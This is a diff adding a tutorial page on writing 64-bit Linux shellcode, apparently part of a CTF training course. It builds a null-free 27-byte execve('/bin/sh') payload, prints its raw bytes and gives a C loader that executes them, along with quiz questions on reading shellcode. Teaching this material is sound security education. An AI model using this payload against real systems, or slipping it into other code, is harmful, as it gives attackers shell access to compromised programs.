@@ -1,0 +1,90 @@
+title = "Writing shellcode"
+summary = "Turn a few lines of assembly into bytes you can run from anywhere, and get rid of the null bytes that stop them working."
+topic = "Exploitation / Shellcode"
+next = ["kr-asm-6", "pc-program-security-39-challenges", "rpi-lab-3-shellcoding", "orw"]
+html = '''
+<p>When you take control of a program's execution, you have to give it something to do. <strong>Shellcode</strong> is a small, self-contained piece of machine code, written so that it works no matter where it lands in memory. The classic goal is to start a shell, which is where the name comes from, but the same skill writes code that opens a file, connects back over the network or just proves you have control. This page builds working shellcode for 64-bit Linux, byte by byte, and every listing here was assembled and run.</p>
+<h2>The one rule: it must be position-independent</h2>
+<p>Shellcode gets copied into whatever buffer your exploit reaches, so you never know its address in advance. That rules out anything that refers to a fixed address. It also cannot rely on the loader to connect library functions, so it does not call <code>printf</code> or <code>system</code>. It talks straight to the kernel with system calls. <a ref="#x86-32">#lesson-x86-32</a> covers the system-call convention; the short version for 64-bit Linux is: the call number in <code>rax</code>, the arguments in <code>rdi</code>, <code>rsi</code>, <code>rdx</code>, <code>r10</code>, <code>r8</code>, <code>r9</code>, then the <code>syscall</code> instruction.</p>
+<h2>A first one: print two bytes and exit</h2>
+<p>Start with something you can see. This makes two system calls: <code>write(1, "hi", 2)</code>, then <code>exit(0)</code>.</p>
+<pre>BITS 64
+_start:
+    push  1
+    pop   rax            ; rax = 1 = SYS_write
+    push  1
+    pop   rdi            ; rdi = 1 = stdout
+    lea   rsi, [rel msg] ; rsi -&gt; the bytes to write
+    push  2
+    pop   rdx            ; rdx = 2 = length
+    syscall
+    push  60
+    pop   rax            ; rax = 60 = SYS_exit
+    xor   edi, edi       ; rdi = 0 = exit code
+    syscall
+msg: db "hi"</pre>
+<p>Look at how each register is loaded. The obvious way, <code>mov rax, 1</code>, assembles to bytes that contain <code>00 00 00</code>, and we are about to see why that is fatal. <code>push 1</code> then <code>pop rax</code> does the same job in three bytes with none of them zero. The <code>lea rsi, [rel msg]</code> gets the address of the message relative to the current instruction, so it is correct wherever the code runs. That is position independence in one line.</p>
+<h2>Why null bytes kill shellcode</h2>
+<p>Assemble that and look at the raw bytes:</p>
+<pre>6a 01 58 6a 01 5f 48 8d 35 0c 00 00 00 6a 02 5a 0f 05 ...</pre>
+<p>There are zero bytes in the middle, from the <code>lea</code>'s small displacement. That matters because shellcode usually arrives through a function like <code>strcpy</code> or <code>gets</code>, which copy a string and <strong>stop at the first zero byte</strong>, since that is how C marks the end of a string. A null byte in your shellcode means everything after it is dropped, and your exploit fails halfway through a register load. So a working shellcode almost always has to be <strong>null-free</strong>. Our two-byte message is fine to run directly, but to deliver it through a string copy you would have to remove those zeros, exactly as we do next for the real payload.</p>
+<h2>The real thing: start a shell, with no null bytes</h2>
+<p>To start a shell we call <code>execve("/bin/sh", NULL, NULL)</code>, which is call number 59. The hard part is getting the string <code>"/bin/sh"</code> into memory without writing a null byte, because the string itself needs a terminating zero. Here is the standard trick:</p>
+<pre>BITS 64
+_start:
+    xor   esi, esi          ; rsi = 0  (argv = NULL)
+    push  rsi               ; push a full zero: the string's terminator
+    mov   rbx, 0xff978cd091969dd1   ; this is NOT "/bin/sh"
+    neg   rbx               ; negate it -&gt; 0x0068732f6e69622f = "/bin/sh\0"
+    push  rbx               ; now "/bin/sh\0" is on the stack
+    mov   rdi, rsp          ; rdi -&gt; "/bin/sh"
+    xor   edx, edx          ; rdx = 0  (envp = NULL)
+    push  59
+    pop   rax               ; rax = 59 = SYS_execve
+    syscall</pre>
+<p>Three ideas are doing the work. First, the terminating zero comes from <code>push rsi</code> after <code>xor esi, esi</code> cleared it, so we never have to write a literal zero. Second, <code>"/bin/sh\0"</code> as a little-endian 64-bit number is <code>0x0068732f6e69622f</code>, and that leading <code>00</code> byte would be a null in the instruction. So instead of loading it, we load its two's complement, <code>0xff978cd091969dd1</code>, which has no zero bytes, and <code>neg</code> turns it back into the value we want at run time. Third, the string is built on the stack, and <code>rsi</code> and <code>rdx</code> are zeroed with <code>xor</code>, whose encoding has no zeros either.</p>
+<p>The result is 27 bytes with not a single null:</p>
+<pre>31 f6 56 48 bb d1 9d 96 91 d0 8c 97 ff 48 f7 db 53 48 89 e7 31 d2 6a 3b 58 0f 05</pre>
+<p>Assembled and dropped into an executable buffer, it spawns a shell. That is a real, complete payload.</p>
+<h2>How to build and test it yourself</h2>
+<p>Assemble to raw bytes with <code>nasm</code>, which is already set up for this in the lab:</p>
+<pre>nasm -f bin shell.asm -o shell.bin</pre>
+<p>Check for null bytes before anything else:</p>
+<pre>python3 -c "b=open('shell.bin','rb').read(); print([i for i,x in enumerate(b) if x==0] or 'clean')"</pre>
+<p>To run it, write a tiny loader in C that maps some executable memory, copies the bytes in and jumps to them:</p>
+<pre>#include &lt;stdio.h&gt;
+#include &lt;string.h&gt;
+#include &lt;sys/mman.h&gt;
+int main(int argc, char **argv) {
+    FILE *f = fopen(argv[1], "rb");
+    unsigned char buf[256];
+    int n = fread(buf, 1, 256, f);
+    void *m = mmap(0, 4096, PROT_READ|PROT_WRITE|PROT_EXEC,
+                   MAP_PRIVATE|MAP_ANONYMOUS, -1, 0);
+    memcpy(m, buf, n);
+    ((void(*)())m)();
+    return 0;
+}</pre>
+<p>Build it with <code>gcc loader.c -o loader</code>, then <code>./loader shell.bin</code> should drop you into a new shell. This loader is also how you test any shellcode you write for a challenge, before you try to deliver it through a real bug.</p>
+<h2>Reading shellcode you did not write</h2>
+<p>Malware and exploits carry shellcode, so you also need to read it. The tells are the ones above in reverse: a run of <code>push</code>/<code>pop</code> pairs loading small constants, <code>xor reg, reg</code> to make a zero, strings built on the stack a few bytes at a time or decoded with <code>neg</code>, <code>xor</code> or <code>add</code>, and a <code>syscall</code> (or <code>int 0x80</code> in 32-bit code) with a recognisable call number just before it. <code>59</code> or <code>0x3b</code> before a <code>syscall</code> is almost always a shell. Disassemble raw bytes with <code>objdump -D -b binary -m i386:x86-64 -M intel file.bin</code>, or paste them into a decompiler's "shellcode" mode.</p>
+<h2>Practice</h2>
+<p><a ref="kr-asm-6">kr-asm-6</a> has you write shellcode under a twist. pwn.college's <a ref="pc-program-security-39-challenges">pc-program-security-39-challenges</a> and <a ref="rpi-lab-3-shellcoding">rpi-lab-3-shellcoding</a> build the skill from the first <code>write</code> to constrained payloads. <a ref="orw">orw</a> is the other classic task: when the shell is blocked, open-read-write the flag file instead, which is just three system calls in a row.</p>
+<h2>Check yourself</h2>
+<ol><li>Your shellcode works when you run it from the loader, but fails when you send it through the program's <code>gets</code> call. What is the most likely reason, and how do you find it?</li></ol>
+<details><summary>Show the answer</summary>
+<p>It contains a null byte, so <code>gets</code> (and the string handling before it) stopped copying partway through. List the zero bytes with the Python one-liner above, then rewrite whichever instruction produced one, usually a <code>mov reg, small_constant</code>, as a <code>push</code>/<code>pop</code> or an <code>xor</code>.</p>
+</details>
+<ol><li>Why does <code>xor eax, eax</code> set all of <code>rax</code> to zero, and why is that useful here?</li></ol>
+<details><summary>Show the answer</summary>
+<p>Writing a 32-bit register zero-extends into the full 64-bit register, so <code>xor eax, eax</code> clears <code>rax</code>. It is useful because its two bytes contain no zero, unlike <code>mov rax, 0</code>, so it makes a zero value without putting a null byte in the payload.</p>
+</details>
+<ol><li>You see <code>push 0x3b; pop rax</code> followed a few instructions later by <code>syscall</code>, with a string being built on the stack just before. What does this code do?</li></ol>
+<details><summary>Show the answer</summary>
+<p><code>0x3b</code> is 59, <code>execve</code>. With a string built on the stack and pointed to by <code>rdi</code>, this is shellcode that starts a program, almost certainly <code>/bin/sh</code>. Check <code>rsi</code> and <code>rdx</code>; if both are zeroed, it is <code>execve("/bin/sh", NULL, NULL)</code>.</p>
+</details>
+<ol><li>Why must shellcode make system calls directly instead of calling a libc function like <code>system</code>?</li></ol>
+<details><summary>Show the answer</summary>
+<p>Shellcode runs on its own, without the loader having resolved library addresses for it, and it does not know where libc sits in the target. A <code>syscall</code> goes straight to the kernel and needs no address to be fixed up. (Return-oriented attacks do reuse libc, but that is a different technique, covered with ROP.)</p>
+</details>
+'''
